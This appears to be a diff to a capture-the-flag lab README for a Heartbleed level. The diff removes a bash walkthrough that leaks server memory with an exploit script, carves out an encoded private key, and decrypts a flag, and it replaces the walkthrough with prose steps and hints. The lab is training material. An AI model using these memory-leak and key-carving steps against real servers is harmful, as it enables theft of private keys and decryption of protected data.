@@ -27,22 +27,18 @@ newlines — so in memory the PEM's **newlines show up as `~` and its spaces as
 `_`**. You'll see it as `-----BEGIN_PRIVATE_KEY-----~MIIE...~-----END_PRIVATE_KEY-----`.
 Convert `~`→newline and `_`→space to rebuild a real key file.
 
-## Steps
+## Approach
 > Assumes the lab is already up. If not, see [docs/how-to-run.md](../../docs/how-to-run.md).
-```bash
-# 1. download the published ciphertext (encrypted to the server's public key)
-curl -s http://localhost:8090/flag2.enc -o flag2.enc
 
-# 2. leak raw memory, then carve the key and undo the ~/_ encoding
-docker compose run --rm -T attacker python3 heartbleedExploit.py vulnerable --raw > leak.bin
-strings leak.bin \
-  | grep -oE '[-]{5}BEGIN_PRIVATE_KEY[-]{5}~[A-Za-z0-9+/=~]+~[-]{5}END_PRIVATE_KEY[-]{5}' \
-  | head -1 | tr '~_' '\n ' > key.pem
-openssl pkey -in key.pem -noout -check   # "Key is valid" means you carved it right
+1. Leak **raw** memory from the vulnerable server and save it to a file — the key
+   is a ~1.6 KB PEM, not a short string, so the hex view you used in level 1 won't
+   do; you want the raw bytes.
+2. Find the one-line PEM in the leak and rebuild a real key file by reversing the
+   `~`/`_` encoding (see the quirk above). Verify it's a valid key before trusting it.
+3. Download the ciphertext the portal publishes and decrypt it with the key you
+   recovered. The plaintext is the flag.
 
-# 3. decrypt the flag with the stolen key
-openssl pkeyutl -decrypt -inkey key.pem -in flag2.enc
-```
+Stuck on the exact commands? Unfold the hints below.
 
 ## Hints
 <details><summary>Hint 1</summary>The hex view is for eyeballing short strings. For a multi-line key you want the raw bytes: run the exploit with <code>--raw</code> and redirect to a file, then search that file.</details>
